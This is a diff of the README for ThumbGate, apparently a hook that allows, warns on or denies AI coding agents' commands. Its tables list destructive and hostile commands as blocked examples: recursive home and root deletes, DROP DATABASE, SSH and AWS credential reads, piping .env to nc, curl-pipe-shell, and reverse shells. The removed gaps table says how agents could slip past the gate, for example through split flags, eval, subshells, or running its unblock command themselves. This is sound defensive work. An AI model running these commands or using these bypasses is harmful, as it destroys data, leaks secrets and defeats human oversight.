@@ -57,23 +57,23 @@ The script installs the newest GitHub release after checking its SHA-256 (macOS,
 
 ## What it blocks today
 
-ThumbGate checks AI coding actions before they run: allow, warn or deny. Results from the real PreToolUse hook on main, December 15, 2026, default install, no strict mode. Replay any row with the `gate-check` command above.
+ThumbGate checks AI coding actions before they run: allow, warn or deny. Results below are from the real PreToolUse hook on main, December 15, 2026, after [#6380](https://github.com/IgorGanapolsky/ThumbGate/pull/6380), default install, no strict mode. The hook parses the command first (quotes, variables, wrappers, nested shells), then applies [docs/SECURITY-BASELINE.md](docs/SECURITY-BASELINE.md). Replay any row with the gate-check command above, or read all 133 cases in the [audit](docs/SECURITY-AUDIT-2026-12-15.md).
 
 | Class | Examples | Default result |
 |---|---|---|
-| Git history and local work | `git push --force`, `git push -f`, `git push origin +main`, `git reset --hard`, `git clean -fdx`, push to main, master or develop | Denied |
-| Recursive deletes | `rm -rf ~`, `rm -rf /`, `rm -rf $HOME`, `find / -delete` | Denied |
-| Databases | `DROP TABLE`, `DROP DATABASE` | Denied |
-| Infrastructure | `terraform destroy`, `kubectl delete`, `aws s3 rm`, `docker system prune -a` | Denied |
-| Secrets in a command or file write | AWS access keys and GitHub tokens in `echo`, `curl`, `Write`, `Edit` | Denied |
-| Credential file reads | `cat ~/.ssh/id_rsa`, `cat ~/.aws/credentials`, `cat .env \| nc host 80` | Denied |
-| Switching ThumbGate off | `pkill -f thumbgate`, editing hooks or config from inside the agent | Denied |
-| Download and run, reverse shells, production deploys, `npm publish`, `--no-verify` | `curl ... \| sh`, `kubectl apply` | Warns. Denied in strict mode (`THUMBGATE_STRICT_ENFORCEMENT=1`) |
-| A command you gave a 👎 | the exact command, and common rewordings | Warns. Denied with `THUMBGATE_THUMBS_DOWN_BLOCKS=1` |
+| Git history and local work | `force-push in several spellings, `git push origin +main`, `git reset --hard`, `git clean -fdx`, deleting the default branch | Denied |
+| Recursive deletes | `rm -rf ~`, `rm -r -f /`, `D=~; rm -rf "$D"`, `(cd /tmp && rm -rf ~)`, `find / -delete` | Denied. A path it cannot resolve, such as `rm -rf $BUILD_DIR`, asks |
+| Databases | `DROP TABLE`, `DROP DATABASE`, `TRUNCATE`, `DELETE` without `WHERE`, `ALTER TABLE ... DROP` through psql, mysql, sqlite3 or an MCP SQL tool | Denied. Running a SQL file named drop or reset asks |
+| Infrastructure | `terraform destroy`, `kubectl delete`, `aws s3 rm`, `docker system prune -a`, cloud database deletes, IAM key and policy grants | Denied |
+| Secrets | provider tokens and high-entropy key values, including AWS secret access keys, in commands, file writes and MCP arguments | Denied |
+| Credential stores and exfiltration | keychain reads, `op item get --reveal`, `~/.ssh`, `~/.aws/credentials`, `.env` or archives sent to paste hosts and unknown hosts, `scp -r ~/.ssh`, DNS built from output | Denied. `gh auth token` and environment dumps ask |
+| Download and run, persistence, agent config | `curl ... \| sh`, shell rc edits, `authorized_keys`, crontab, LaunchAgents, `git config --global core.hooksPath`, writes to `~/.cursor/mcp.json` or `~/.claude` | Denied. `systemctl --user enable` asks |
+| Privilege and defense evasion | sudoers edits, setuid, firewall or Gatekeeper shutdowns, reverse shells | Denied |
+| Switching ThumbGate off | `pkill -f thumbgate`, editing hooks or config, an agent running `thumbgate unblock` | Denied |
+| Supply chain | registry swaps and plain-HTTP package indexes | Denied. URL and git installs, typosquats, `npx -y` and `npm publish` ask |
+| Production deploys, network egress, a command you gave a 👎 | `kubectl apply`, `curl` to an unknown host | Warns. Denied in strict mode (`THUMBGATE_STRICT_ENFORCEMENT=1`) |
 
-Warn means the command can still run. Two known false alarms: strict mode also flags some harmless commands such as `chmod +x scripts/build.sh`, and a plain `echo` that contains a force-push string is denied.
-
-**What it misses today** is listed in [Security model](#security-model), each with a public issue. Do not read this table as coverage of everything a hostile agent could do.
+Ask means the host asks you before the call runs. Warn means the command can still run. Ordinary work such as `git status` and `npm ci` is allowed; some routine commands, for example `rm -rf node_modules`, still draw a warning. `THUMBGATE_ENFORCEMENT=warn` turns the high and medium rules into warnings; the catastrophic tier (home or root deletes, force-push, `DROP`, reverse shells, tampering, agent self-unblock) always denies.
 
 ## How 👎 learning works
 
@@ -82,20 +82,9 @@ Warn means the command can still run. Two known false alarms: strict mode also f
 3. In a new session the same command is flagged before it runs. By default the check warns and the command can still run. After three matching 👎 it is marked to block, which applies when `THUMBGATE_THUMBS_DOWN_BLOCKS=1` is set.
 4. `thumbgate effect` counts repeat mistakes per 100, and `thumbgate improve` proposes loosening or tightening. Nothing changes without `--apply`. The model is never retrained.
 
-Measured with the misses (10 scenarios we wrote, replay of the real hooks, two identical runs; not measured: whether a live agent proposes the mistake less often):
+Measured with the misses (exact repeats 10 of 10; rewordings written blind 10 of 20 by the lesson; near-miss commands falsely flagged 3 of 19). Full table, method and every miss: [docs/LEARNING-BENCHMARK.md](docs/LEARNING-BENCHMARK.md).
 
-| After 10 thumbs-downs | Noticed |
-|---|---|
-| Exact repeats | 10 of 10 |
-| Rewordings written blind (fresh set, 14 Dec) | 10 of 20 by the lesson, 13 of 20 by any check |
-| Rewordings we wrote | 14 of 20 |
-| Near-miss commands falsely flagged | 3 of 19 (1 from the lesson, 2 from other checks; 5 of 20 before the Dec 12 fix) |
-| Repeats that ran unwarned over 8 sessions | 4 of 30 (30 of 30 without ThumbGate; 23 of 30 with the free limits) |
-| With the free limits left on | 3 of 10 lessons kept |
-
-Method and every miss: [benchmark](https://thumbgate.ai/learn/how-we-test-whether-learned-rules-help). Commands: `node scripts/three-arm-benchmark.js`, `node scripts/repeat-curve-benchmark.js`.
-
-Release a hold with `thumbgate holds release`. Lift one gate for up to 24 hours with `thumbgate unblock <gate-id> --reason "why"`; catastrophic, secret and self-protect gates cannot be lifted. See what fired with `thumbgate dashboard --open`.
+Release a hold with `thumbgate holds release`. Lift one gate for up to 24 hours with `thumbgate unblock <gate-id> --reason "why"` (not catastrophic, secret or self-protect gates). See what fired: `thumbgate dashboard --open`.
 
 ## Team policy and audit
 
@@ -110,25 +99,7 @@ Team is $24 per user per month, 2 seats minimum, with a 14-day free trial (card 
 
 ## Security model
 
-**Design.** The decision is made by code in the hook, not by the model. It runs locally and does not need a cloud service. Rules are files you own. Catastrophic, secret and self-protect gates cannot be lifted from inside the agent's session by design.
-
-**Fail mode.** If the gate runtime is missing, the default is to fail open and let the call run. Set `THUMBGATE_FAIL_MODE=closed` to refuse instead (shipped in [#6370](https://github.com/IgorGanapolsky/ThumbGate/pull/6370)).
-
-**What it is not.** Not a sandbox or an OS boundary. It sees the tool call the agent hands to the host, not what a process does after an approved call. A script the agent writes to a file and then runs is not read. It does not stop prompt injection; it limits what an injected agent can do through the patterns it knows.
-
-**Known gaps today.** We red-team ourselves in public. Each item has an open issue with an exact repro, and the order of attack is tracked in [#6359](https://github.com/IgorGanapolsky/ThumbGate/issues/6359).
-
-| Gap on main today | Issue |
-|---|---|
-| Matching is on the raw command string, so some rewordings get through (split flags such as `rm -r -f /`, variables, `eval`, a subshell `cd`) | [#6337](https://github.com/IgorGanapolsky/ThumbGate/issues/6337) |
-| Most checks warn instead of deny unless strict mode is on | [#6344](https://github.com/IgorGanapolsky/ThumbGate/issues/6344) |
-| Destructive SQL: `TRUNCATE`, `DELETE` without `WHERE`, `ALTER TABLE ... DROP COLUMN` run | [#6339](https://github.com/IgorGanapolsky/ThumbGate/issues/6339) |
-| AWS secret access keys are not detected | [#6340](https://github.com/IgorGanapolsky/ThumbGate/issues/6340) |
-| Non-shell tools: generic MCP tools and writes outside the repo are not inspected | [#6341](https://github.com/IgorGanapolsky/ThumbGate/issues/6341) |
-| An agent can run `thumbgate unblock` on a lifted-able gate itself | [#6342](https://github.com/IgorGanapolsky/ThumbGate/issues/6342) |
-| Credential-store reads, exfiltration, download-and-run, persistence, agent-config writes and supply-chain installs are warned or allowed | [#6345](https://github.com/IgorGanapolsky/ThumbGate/issues/6345) to [#6349](https://github.com/IgorGanapolsky/ThumbGate/issues/6349), [#6351](https://github.com/IgorGanapolsky/ThumbGate/issues/6351) |
-
-Full threat model, the guidance behind our default policy and the evidence: [docs/THREAT_MODEL.md](docs/THREAT_MODEL.md), [SECURITY.md](SECURITY.md). Report a bypass: [open an issue](https://github.com/IgorGanapolsky/ThumbGate/issues/new). This section is updated whenever a fix merges.
+Code in the hook decides, not the model, locally. If the gate runtime is missing it fails closed (`THUMBGATE_FAIL_MODE=open` restores fail-open). It is not a sandbox and does not stop prompt injection. We red-teamed ourselves on December 15 and published the failures. Design, results and open gaps: [docs/SECURITY-MODEL.md](docs/SECURITY-MODEL.md).
 
 ## Pricing
 
@@ -145,7 +116,9 @@ The SDK in [`adapters/chatbot`](adapters/chatbot/README.md) puts the same check 
 ## More
 
 - [Full README](docs/README-DETAILS.md): how enforcement works, gate coverage by host, integrations, product facts and project background.
-- [Docs index](docs/INDEX.md) · [Architecture](docs/ARCHITECTURE-SCORECARD.md) · [Security](SECURITY.md) · [Changelog](CHANGELOG.md) · [Contributing](CONTRIBUTING.md)
+- [Progressive guide](docs/GUIDE.md) · [Docs index](docs/INDEX.md) · [Architecture](docs/ARCHITECTURE-SCORECARD.md) · [Security](SECURITY.md) · [Changelog](CHANGELOG.md) · [Contributing](CONTRIBUTING.md)
+- Agent work contract: [WORKFLOW.md](docs/WORKFLOW.md) and the [ready-for-agent intake template](.github/ISSUE_TEMPLATE/ready-for-agent.yml).
+- MCP clients (Glama and others) start the stdio server with `npx -y thumbgate serve`. Do **not** use `npm start` for MCP; it starts the HTTP API.
 - Questions and bugs: [GitHub issues](https://github.com/IgorGanapolsky/ThumbGate/issues).
 
 ## License
